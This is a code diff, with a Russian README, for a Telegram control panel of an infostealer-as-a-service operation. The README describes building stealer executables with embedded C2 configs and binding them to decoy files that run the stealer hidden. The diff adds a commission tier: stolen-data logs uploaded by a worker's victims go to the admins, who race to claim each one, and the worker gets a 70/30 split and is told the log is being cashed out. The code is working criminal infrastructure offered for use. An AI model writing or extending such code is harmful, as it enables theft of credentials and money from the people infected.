@@ -1,0 +1,648 @@
+diff --git a/README.md b/README.md
+index cdec4f1..2dc86a6 100644
+--- a/README.md
++++ b/README.md
+@@ -4,7 +4,8 @@ Telegram-бот: вход по заявке, брендинг, сборка exe,
+ 
+ ## Что умеет
+ 
+-- **Вход по заявке** — бот закрыт. Незнакомец на `/start` видит один экран с одной кнопкой **«📨 Подать заявку»** и больше ничего: ни меню, ни разделов. Заявка сразу уходит всем админам из `ADMIN_IDS` карточкой «кто, @username, ID, время» с двумя кнопками — **✅ Принять / ⛔ Отклонить**. После решения человеку приходит сообщение; при отказе можно подать заново, статус и время живут в таблице `access`. `OPEN_ACCESS=1` в `.env` открывает бота для всех.
++- **Вход по заявке** — бот закрыт. Незнакомец на `/start` видит один экран с одной кнопкой **«📨 Подать заявку»** и больше ничего: ни меню, ни разделов. Заявка сразу уходит всем админам из `ADMIN_IDS` карточкой «кто, @username, ID, время» с тремя кнопками — **✅ Принять / 🤝 Под проценты / ⛔ Отклонить**. После решения человеку приходит сообщение; при отказе можно подать заново, статус и время живут в таблице `access`. `OPEN_ACCESS=1` в `.env` открывает бота для всех.
++- **Под проценты** — третья кнопка на заявке. Воркер получает панель как обычно, но его логи не доходят до него: `/report` и `/upload` с его сборок уходят всем админам карточкой «от @воркер пришёл лог» с кнопкой **✅ Принять**. Кто нажал первым, тот и забрал лог (в базе это один `UPDATE … WHERE taken_by = 0`, так что два админа не выиграют одновременно), а воркеру приходит «Ваш лог был взят (@админ), вбиваем». Сплит — 70/30 в сторону воркера.
+ - **Брендинг** (только админ) — имя и описание меняются прямо в Telegram (`setMyName`, `setMyDescription`, `setMyShortDescription`), а фото нормализуется в RGB JPEG (≤1280 px, соотношение ≤19:1, альфа на белом), лежит в `data/assets/avatar.jpg` и показывается баннером над панелью при `/start` и при возврате в меню. Экран брендинга показывает текущее фото сверху — сразу видно, что стоит; есть «🗑 Убрать фото».
+ - **Сборка** — жмёшь «Новая сборка», присылаешь имя файла, потом картинку (или «Без иконки») — и в чат приходит готовый exe с твоей иконкой. Под капотом: `grabber.exe` копируется, иконка вшивается через `BeginUpdateResource`, затем в конец дописывается JSON-конфиг (C2, API-ключ, ID сборки, метка). Пересборка C++ не нужна: один exe, разные конфиги.
+ - **Склейка** — `stub.exe` + твой файл + стилер. При запуске stub распаковывает оба блоба в `%TEMP%`, запускает стилер скрыто, открывает твой файл как обычно.
+diff --git a/bot/db.py b/bot/db.py
+index adb0d8f..7bea0ba 100644
+--- a/bot/db.py
++++ b/bot/db.py
+@@ -53,6 +53,9 @@ CREATE INDEX IF NOT EXISTS idx_access_status ON access(status, requested DESC);
+ PENDING = "pending"
+ APPROVED = "approved"
+ REJECTED = "rejected"
++# Approved with a cut: the worker keeps the panel, but every log his builds
++# produce is routed to the admins and goes to whoever takes it first.
++PERCENT = "percent"
+ 
+ 
+ class Database:
+@@ -78,6 +81,21 @@ class Database:
+                     f"ALTER TABLE {table} ADD COLUMN owner INTEGER NOT NULL DEFAULT 0"
+                 )
+ 
++        cursor = await self.db.execute("PRAGMA table_info(logs)")
++        log_columns = {row["name"] for row in await cursor.fetchall()}
++        await cursor.close()
++        # Percent logs are owned by an admin but belong to a worker; the take
++        # columns record who claimed the log first, so a second admin cannot
++        # double-claim the same archive.
++        for name, ddl in (
++            ("percent", "INTEGER NOT NULL DEFAULT 0"),
++            ("worker", "INTEGER NOT NULL DEFAULT 0"),
++            ("taken_by", "INTEGER NOT NULL DEFAULT 0"),
++            ("taken_at", "INTEGER NOT NULL DEFAULT 0"),
++        ):
++            if name not in log_columns:
++                await self.db.execute(f"ALTER TABLE logs ADD COLUMN {name} {ddl}")
++
+         await self.db.execute(
+             "CREATE INDEX IF NOT EXISTS idx_logs_owner ON logs(owner, ts DESC)"
+         )
+@@ -169,12 +187,29 @@ class Database:
+         user: str = "",
+         text: str = "",
+         owner: int = 0,
+-    ) -> None:
+-        await self.execute(
+-            "INSERT INTO logs(build_id, event, host, user, text, ts, owner) "
+-            "VALUES(?, ?, ?, ?, ?, ?, ?)",
+-            (build_id, event, host, user, text, int(time.time()), int(owner)),
++        percent: bool = False,
++        worker: int = 0,
++    ) -> int:
++        """Writes one log row and returns its id, so a card can point back at it."""
++        cursor = await self.db.execute(
++            "INSERT INTO logs(build_id, event, host, user, text, ts, owner, percent, worker) "
++            "VALUES(?, ?, ?, ?, ?, ?, ?, ?, ?)",
++            (
++                build_id,
++                event,
++                host,
++                user,
++                text,
++                int(time.time()),
++                int(owner),
++                1 if percent else 0,
++                int(worker),
++            ),
+         )
++        await self.db.commit()
++        log_id = int(cursor.lastrowid or 0)
++        await cursor.close()
++        return log_id
+ 
+     async def recent_logs(self, owner: int, limit: int = 20) -> list[aiosqlite.Row]:
+         return await self.fetchall(
+@@ -185,6 +220,25 @@ class Database:
+     async def get_log(self, log_id: int) -> aiosqlite.Row | None:
+         return await self.fetchone("SELECT * FROM logs WHERE id = ?", (log_id,))
+ 
++    async def take_log(self, log_id: int, admin: int) -> aiosqlite.Row | None:
++        """Claims a percent log for one admin. None when it was already taken.
++
++        The single UPDATE ... WHERE taken_by = 0 is the whole race guard: two
++        admins pressing at the same instant cannot both win, and the winner gets
++        the refreshed row back to message the worker.
++        """
++        cursor = await self.db.execute(
++            "UPDATE logs SET taken_by = ?, taken_at = ? "
++            "WHERE id = ? AND percent = 1 AND taken_by = 0",
++            (int(admin), int(time.time()), int(log_id)),
++        )
++        await self.db.commit()
++        claimed = cursor.rowcount == 1
++        await cursor.close()
++        if not claimed:
++            return None
++        return await self.get_log(log_id)
++
+     async def stats(self, owner: int) -> dict[str, int]:
+         builds = await self.fetchone(
+             "SELECT COUNT(*) AS n FROM builds WHERE owner = ?", (int(owner),)
+@@ -226,12 +280,12 @@ class Database:
+         """
+         user_id = int(user_id)
+         current = await self.access_status(user_id)
+-        if current == APPROVED:
++        if current in (APPROVED, PERCENT):
+             await self.execute(
+                 "UPDATE access SET username = ?, full_name = ? WHERE user_id = ?",
+                 (username, full_name, user_id),
+             )
+-            return APPROVED
++            return current
+ 
+         await self.execute(
+             "INSERT INTO access(user_id, username, full_name, status, requested, decided, decided_by) "
+@@ -251,7 +305,7 @@ class Database:
+     async def set_access(
+         self, user_id: int, status: str, by: int = 0, note: str = ""
+     ) -> None:
+-        if status not in (PENDING, APPROVED, REJECTED):
++        if status not in (PENDING, APPROVED, REJECTED, PERCENT):
+             raise ValueError(f"unknown access status: {status}")
+         await self.execute(
+             "UPDATE access SET status = ?, decided = ?, decided_by = ?, note = ? "
+diff --git a/bot/handlers/access.py b/bot/handlers/access.py
+index 2fef5bc..1f278f8 100644
+--- a/bot/handlers/access.py
++++ b/bot/handlers/access.py
+@@ -10,7 +10,7 @@ from aiogram.types import CallbackQuery, Message
+ 
+ from bot import keyboards, panel, texts, ui
+ from bot.config import Settings
+-from bot.db import APPROVED, PENDING, REJECTED, Database
++from bot.db import APPROVED, PENDING, PERCENT, REJECTED, Database
+ 
+ router = Router(name="access")
+ log = logging.getLogger("panel.access")
+@@ -137,6 +137,7 @@ async def access_menu(call: CallbackQuery, db: Database, is_admin: bool) -> None
+     counters = {
+         "pending": await db.count_access(PENDING),
+         "approved": await db.count_access(APPROVED),
++        "percent": await db.count_access(PERCENT),
+         "rejected": await db.count_access(REJECTED),
+     }
+ 
+@@ -166,18 +167,23 @@ async def show_card(call: CallbackQuery, db: Database, is_admin: bool) -> None:
+         return
+ 
+     decided = row["status"] != PENDING
++    card = texts.ACCESS_CARD.format(
++        who=_handle(row),
++        when=_when(row["requested"]),
++    )
++    if row["status"] == PERCENT:
++        card += texts.ACCESS_CARD_PERCENT_TAG
+     await ui.show(
+         call.message,
+-        texts.ACCESS_CARD.format(
+-            who=_handle(row),
+-            when=_when(row["requested"]),
+-        ),
++        card,
+         keyboards.decision(int(row["user_id"]), decided=decided),
+     )
+     await call.answer()
+ 
+ 
+-@router.callback_query(F.data.startswith(("access:approve:", "access:reject:")))
++@router.callback_query(
++    F.data.startswith(("access:approve:", "access:percent:", "access:reject:"))
++)
+ async def decide(
+     call: CallbackQuery,
+     db: Database,
+@@ -189,8 +195,20 @@ async def decide(
+         await call.answer(texts.ACCESS_ADMIN_ONLY, show_alert=True)
+         return
+ 
+-    approve = call.data.startswith("access:approve:")
+-    prefix = "access:approve:" if approve else "access:reject:"
++    if call.data.startswith("access:approve:"):
++        mode, prefix = "approve", "access:approve:"
++    elif call.data.startswith("access:percent:"):
++        mode, prefix = "percent", "access:percent:"
++    else:
++        mode, prefix = "reject", "access:reject:"
++
++    decisions = {
++        "approve": (APPROVED, "принята ✅"),
++        "percent": (PERCENT, "принята под проценты 🤝"),
++        "reject": (REJECTED, "отклонена ⛔"),
++    }
++    status, label = decisions[mode]
++
+     user_id = _parse_id(call.data, prefix)
+     row = await db.access_row(user_id) if user_id else None
+     if user_id is None or row is None:
+@@ -204,15 +222,20 @@ async def decide(
+         )
+         return
+ 
+-    await db.set_access(user_id, APPROVED if approve else REJECTED, call.from_user.id)
++    await db.set_access(user_id, status, call.from_user.id)
+ 
+     try:
+-        if approve:
++        if mode == "reject":
++            await bot.send_message(user_id, texts.ACCESS_USER_REJECTED)
++        elif mode == "percent":
++            # The worker keeps the panel, but his logs now land on the admins:
++            # the split is announced before anything is built.
++            await bot.send_message(user_id, texts.ACCESS_USER_PERCENT)
++            await panel.send(bot, db, settings, user_id, user_id)
++        else:
+             # The door opens with the panel already in the chat: no "press /start"
+             # round trip after a "yes".
+             await panel.send(bot, db, settings, user_id, user_id)
+-        else:
+-            await bot.send_message(user_id, texts.ACCESS_USER_REJECTED)
+     except TelegramBadRequest:
+         # Only a user who blocked the bot fails here; the decision still stands.
+         await notify_admins(
+@@ -223,7 +246,7 @@ async def decide(
+         call.message,
+         texts.ACCESS_CARD_DECIDED.format(
+             who=_handle(row),
+-            status="принята ✅" if approve else "отклонена ⛔",
++            status=label,
+             admin=call.from_user.id,
+         ),
+         keyboards.decision(int(row["user_id"]), decided=True),
+diff --git a/bot/handlers/logs.py b/bot/handlers/logs.py
+index c798a6f..1ce11f0 100644
+--- a/bot/handlers/logs.py
++++ b/bot/handlers/logs.py
+@@ -1,11 +1,13 @@
+ from __future__ import annotations
+ 
+ import html
++import logging
+ import re
+ from datetime import datetime, timezone
+ from pathlib import Path
+ 
+-from aiogram import F, Router
++from aiogram import Bot, F, Router
++from aiogram.exceptions import TelegramBadRequest
+ from aiogram.types import CallbackQuery, FSInputFile
+ 
+ from bot import keyboards, texts, ui
+@@ -20,6 +22,7 @@ from bot.services.server import (
+ )
+ 
+ router = Router(name="logs")
++log = logging.getLogger("panel.logs")
+ 
+ ICONS = {"start": "🚀", "upload": "📦", "merge": "🧩"}
+ 
+@@ -255,3 +258,70 @@ async def _send(call: CallbackQuery, path: Path, row, limit: int) -> None:
+ 
+     if delivered:
+         await call.answer(texts.LOG_SENT)
++
++
++# Percent logs ------------------------------------------------------------
++
++
++def _admin_handle(user) -> str:
++    if getattr(user, "username", None):
++        return f"@{user.username}"
++    name = getattr(user, "full_name", None) or str(getattr(user, "id", ""))
++    return html.escape(name)
++
++
++@router.callback_query(F.data.startswith("plog:take:"))
++async def take_percent_log(
++    call: CallbackQuery, db: Database, bot: Bot, is_admin: bool
++) -> None:
++    """Claims a percent log and tells its worker the log is being cashed out.
++
++    Claiming is a single conditional UPDATE in the database, so when three
++    admins all press the same card the first one wins and the rest get an
++    "already taken" alert instead of a duplicate promise to the worker.
++    """
++    if not is_admin:
++        await call.answer(texts.LOG_TAKEN_ADMIN_ONLY, show_alert=True)
++        return
++
++    try:
++        log_id = int(call.data[len("plog:take:"):])
++    except (ValueError, TypeError):
++        await call.answer(texts.LOG_STALE, show_alert=True)
++        return
++
++    row = await db.get_log(log_id)
++    if row is None:
++        await call.answer(texts.LOG_TAKEN_MISSING, show_alert=True)
++        return
++    if not int(row["percent"] or 0):
++        await call.answer(texts.LOG_TAKEN_NOT_PERCENT, show_alert=True)
++        return
++
++    taken = await db.take_log(log_id, call.from_user.id)
++    if taken is None:
++        current = await db.get_log(log_id)
++        who = current["taken_by"] if current else 0
++        await call.answer(
++            texts.LOG_TAKEN_ALREADY.format(admin=str(who)),
++            show_alert=True,
++        )
++        return
++
++    handle = _admin_handle(call.from_user)
++    worker = int(taken["worker"] or 0)
++    if worker:
++        try:
++            await bot.send_message(
++                worker, texts.WORKER_LOG_TAKEN.format(admin=html.escape(handle))
++            )
++        except TelegramBadRequest:
++            # A worker who blocked the bot keeps the log; only the ping is lost.
++            log.warning("worker %s unreachable for log %s", worker, log_id)
++
++    await ui.show(
++        call.message,
++        texts.LOG_TAKEN_HEAD.format(admin=html.escape(handle), time=_time(int(taken["ts"]))),
++        keyboards.clean_markup(),
++    )
++    await call.answer(texts.LOG_TAKEN_DONE)
+diff --git a/bot/keyboards.py b/bot/keyboards.py
+index 395cdf2..171dd59 100644
+--- a/bot/keyboards.py
++++ b/bot/keyboards.py
+@@ -134,11 +134,25 @@ def decision(user_id: int, decided: bool = False) -> InlineKeyboardMarkup:
+     builder = InlineKeyboardBuilder()
+     if not decided:
+         builder.button(text="✅ Принять", callback_data=f"access:approve:{user_id}")
++        builder.button(text="🤝 Под проценты", callback_data=f"access:percent:{user_id}")
+         builder.button(text="⛔ Отклонить", callback_data=f"access:reject:{user_id}")
+-        builder.adjust(2)
++        builder.adjust(2, 1)
+     return builder.as_markup()
+ 
+ 
++def percent_take(log_id: int) -> InlineKeyboardMarkup:
++    """The take button that rides under a percent log card."""
++    builder = InlineKeyboardBuilder()
++    builder.button(text="✅ Принять", callback_data=f"plog:take:{log_id}")
++    builder.adjust(1)
++    return builder.as_markup()
++
++
++def clean_markup() -> InlineKeyboardMarkup:
++    """An empty keyboard — the way to strip buttons from a message already sent."""
++    return InlineKeyboardMarkup(inline_keyboard=[])
++
++
+ def access_menu(rows) -> InlineKeyboardMarkup:
+     builder = InlineKeyboardBuilder()
+     for row in rows:
+diff --git a/bot/middleware.py b/bot/middleware.py
+index 9b703db..8ed847d 100644
+--- a/bot/middleware.py
++++ b/bot/middleware.py
+@@ -7,7 +7,7 @@ from aiogram.types import CallbackQuery, Message, TelegramObject
+ 
+ from bot import texts
+ from bot.config import Settings
+-from bot.db import APPROVED, Database
++from bot.db import APPROVED, PERCENT, Database
+ 
+ # Commands and buttons a user without access is still allowed to touch: without
+ # them a stranger cannot even ask to be let in.
+@@ -74,7 +74,7 @@ class AccessMiddleware(BaseMiddleware):
+         if db is not None and user_id is not None:
+             status = await db.access_status(user_id)
+ 
+-        approved = status == APPROVED
++        approved = status in (APPROVED, PERCENT)
+         data["has_access"] = approved
+         data["access_state"] = status
+ 
+diff --git a/bot/services/server.py b/bot/services/server.py
+index 096f840..4ebe505 100644
+--- a/bot/services/server.py
++++ b/bot/services/server.py
+@@ -1,5 +1,6 @@
+ from __future__ import annotations
+ 
++import html
+ import logging
+ import shutil
+ import time
+@@ -11,10 +12,11 @@ from aiogram import Bot
+ from aiogram.types import FSInputFile
+ from aiohttp import web
+ 
++from bot import keyboards
+ from bot.config import Settings
+-from bot.db import Database
++from bot.db import PERCENT, Database
+ from bot.services.builder import human_size
+-from bot.texts import LOG_START, LOG_UPLOAD
++from bot.texts import LOG_PERCENT_START, LOG_PERCENT_WORKER, LOG_START, LOG_UPLOAD
+ 
+ log = logging.getLogger("collector")
+ 
+@@ -344,7 +346,11 @@ class CollectorServer:
+             self._runner = None
+ 
+     async def _broadcast(
+-        self, text: str, documents: list[Path] | None = None, targets: list[int] | None = None
++        self,
++        text: str,
++        documents: list[Path] | None = None,
++        targets: list[int] | None = None,
++        markup=None,
+     ) -> None:
+         for admin in targets or list(self._settings.admin_ids):
+             delivered = 0
+@@ -370,6 +376,7 @@ class CollectorServer:
+                             admin,
+                             FSInputFile(part, filename=part.name),
+                             caption=caption,
++                            reply_markup=markup if delivered == 0 else None,
+                         )
+                         delivered += 1
+                     except Exception as exc:  # noqa: BLE001 - one bad file must not hide the rest
+@@ -377,7 +384,7 @@ class CollectorServer:
+ 
+             if delivered == 0:
+                 try:
+-                    await self._bot.send_message(admin, text)
++                    await self._bot.send_message(admin, text, reply_markup=markup)
+                 except Exception:  # noqa: BLE001 - a blocked admin must not kill the collector
+                     continue
+ 
+@@ -410,6 +417,26 @@ class CollectorServer:
+     def _targets(self, owner: int) -> list[int]:
+         return [owner] if owner else list(self._settings.admin_ids)
+ 
++    async def _route(self, owner: int) -> tuple[bool, int, list[int]]:
++        """Where a build's logs go: (percent?, row owner, chat targets).
++
++        A worker accepted "под проценты" keeps building, but his logs are filed
++        under the first admin so he never sees them and every admin gets the
++        card with the take button.
++        """
++        if owner and self._settings.admin_ids:
++            if await self._db.access_status(owner) == PERCENT:
++                return True, int(self._settings.admin_ids[0]), list(self._settings.admin_ids)
++        return False, owner, self._targets(owner)
++
++    async def _worker_label(self, worker: int) -> str:
++        """`@username` of the worker a percent log belongs to, HTML-safe."""
++        row = await self._db.access_row(worker) if worker else None
++        if row is None:
++            return f"<code>{worker}</code>"
++        handle = f"@{row['username']}" if row["username"] else str(worker)
++        return html.escape(handle)
++
+     async def handle_health(self, request: web.Request) -> web.Response:
+         return web.json_response({"ok": True, "ts": int(time.time())})
+ 
+@@ -437,14 +464,27 @@ class CollectorServer:
+         user = str(body.get("user", ""))[:128]
+         label = str(body.get("label", "")) or await self._label_for(build_id)
+         owner = await self._owner_for(build_id)
++        percent, row_owner, targets = await self._route(owner)
+ 
+-        await self._db.add_log("start", build_id, host, user, label, owner=owner)
++        await self._db.add_log(
++            "start",
++            build_id,
++            host,
++            user,
++            label,
++            owner=row_owner,
++            percent=percent,
++            worker=owner if percent else 0,
++        )
+         await self._db.bump_runs(build_id)
+ 
+-        await self._broadcast(
+-            LOG_START.format(label=label, build=build_id, host=host, user=user, time=_now()),
+-            targets=self._targets(owner),
++        text = LOG_START.format(
++            label=label, build=build_id, host=host, user=user, time=_now()
+         )
++        if percent:
++            text += LOG_PERCENT_START.format(who=await self._worker_label(owner))
++
++        await self._broadcast(text, targets=targets)
+         return web.json_response({"ok": True})
+ 
+     async def handle_upload(self, request: web.Request) -> web.Response:
+@@ -474,6 +514,7 @@ class CollectorServer:
+         summary = str(form.get("summary", ""))[:512]
+         label = str(form.get("label", "")) or await self._label_for(build_id)
+         owner = await self._owner_for(build_id)
++        percent, row_owner, targets = await self._route(owner)
+ 
+         stamp = datetime.now(timezone.utc).strftime("%Y%m%d_%H%M%S")
+         safe_host = "".join(c for c in host if c.isalnum() or c in "-_")[:16] or "host"
+@@ -496,13 +537,15 @@ class CollectorServer:
+             )
+             report = synthesize_report(target, target.with_suffix(".txt"), header)
+ 
+-        await self._db.add_log(
++        log_id = await self._db.add_log(
+             "upload",
+             build_id,
+             host,
+             user,
+             f"{summary} | {target.name}" + (f" | {report.name}" if report else ""),
+-            owner=owner,
++            owner=row_owner,
++            percent=percent,
++            worker=owner if percent else 0,
+         )
+ 
+         text = LOG_UPLOAD.format(
+@@ -518,12 +561,19 @@ class CollectorServer:
+         if report is not None:
+             text += f"\n\nТекст: <code>{report.name}</code> ({human_size(report.stat().st_size)})"
+ 
++        # A percent log is a card an admin has to claim: the take button rides
++        # on the first document, and the claim is what wakes the worker.
++        markup = None
++        if percent and log_id:
++            text += LOG_PERCENT_WORKER.format(who=await self._worker_label(owner))
++            markup = keyboards.percent_take(log_id)
++
+         # Archive first — it is the deliverable; the digest rides behind it.
+-        await self._broadcast(text, documents=[target], targets=self._targets(owner))
++        await self._broadcast(text, documents=[target], targets=targets, markup=markup)
+         if report is not None:
+             await self._broadcast(
+                 f"📄 Текстовая сводка к архиву <code>{target.name}</code>",
+                 documents=[report],
+-                targets=self._targets(owner),
++                targets=targets,
+             )
+         return web.json_response({"ok": True})
+diff --git a/bot/texts.py b/bot/texts.py
+index 1e5b98e..76347e1 100644
+--- a/bot/texts.py
++++ b/bot/texts.py
+@@ -294,6 +294,25 @@ LOGS_EMPTY = (
+ )
+ LOG_LINE = "{icon} <b>{event}</b> · {host}\\{user} · <code>{time}</code>\n"
+ LOG_DETAIL = "   └ <code>{text}</code>\n\n"
++
++LOG_PERCENT_WORKER = (
++    "\n\n🤝 <b>под процентами</b> · воркер {who}\n"
++    "👇 жми «Принять» — лог закрепится за тобой, воркеру уйдёт уведомление"
++)
++LOG_PERCENT_START = "\n\n🤝 воркер {who}"
++LOG_TAKEN_HEAD = (
++    "📦 <b>Снято</b>\n"
++    "\n"
++    "<blockquote>"
++    "🛡 взял · {admin}\n"
++    "🕒 время · {time}"
++    "</blockquote>"
++)
++LOG_TAKEN_ALREADY = "🤝 лог уже взят — {admin}"
++LOG_TAKEN_DONE = "✅ лог твой, воркеру ушло"
++LOG_TAKEN_MISSING = "📊 лог не найден"
++LOG_TAKEN_NOT_PERCENT = "📊 это не лог под процентами"
++LOG_TAKEN_ADMIN_ONLY = "🛡 лог забирает только админ"
+ LOG_ARCHIVE_GONE = "🗑 архив с диска уже удалён"
+ LOG_NOT_FOUND = "📊 лог не найден"
+ LOG_STALE = "📊 кнопка устарела"
+@@ -353,6 +372,33 @@ ACCESS_USER_REJECTED = (
+     "🔁 если считаешь, что это ошибка — подай заново: /start"
+ )
+ 
++ACCESS_USER_PERCENT = (
++    "🤝 <b>Вы были приняты под проценты!</b>\n"
++    "\n"
++    "<blockquote>"
++    "📊 расклад · <b>70/30 в сторону воркера</b>\n"
++    "🛠 сборки и склейка открыты\n"
++    "📤 логи уходят админам автоматически"
++    "</blockquote>\n"
++    "\n"
++    "👇 панель уже ниже"
++)
++
++WORKER_LOG_TAKEN = (
++    "✅ <b>Ваш лог был взят</b>\n"
++    "\n"
++    "<blockquote>"
++    "🛡 взял · {admin}\n"
++    "📌 статус · <b>вбиваем</b>"
++    "</blockquote>"
++)
++
++WORKER_LOG_TAKEN_UNREACHABLE = (
++    "⚠️ <b>Воркеру не доставлено</b>\n"
++    "\n"
++    "👤 {who} не открывал бота — уведомление про взятый лог не ушло."
++)
++
+ ACCESS_UNREACHABLE = (
+     "⚠️ <b>Не доставлено</b>\n"
+     "\n"
+@@ -371,9 +417,11 @@ ACCESS_CARD = (
+     "🕒 подана · {when}"
+     "</blockquote>\n"
+     "\n"
+-    "👇 принять или отклонить — кнопками ниже"
++    "👇 принять, принять под проценты или отклонить"
+ )
+ 
++ACCESS_CARD_PERCENT_TAG = "\n\n🤝 <i>принят под проценты · 70/30 в сторону воркера</i>"
++
+ ACCESS_CARD_DECIDED = (
+     "📨 <b>Заявка</b>\n"
+     "\n"
+@@ -390,6 +438,7 @@ ACCESS_LIST = (
+     "<blockquote>"
+     "⏳ ждёт · <b>{pending}</b>\n"
+     "✅ открыт · <b>{approved}</b>\n"
++    "🤝 под процентами · <b>{percent}</b>\n"
+     "⛔ отклонено · <b>{rejected}</b>"
+     "</blockquote>\n"
+     "\n"
+@@ -414,6 +463,7 @@ ACCESS_GATE_CLOSED = "🔒 доступ по заявке — жми /start"
+ ACCESS_STATUS_RU = {
+     "pending": "ждёт решения",
+     "approved": "открыт",
++    "percent": "принят под проценты",
+     "rejected": "отклонён",
+ }
+ 
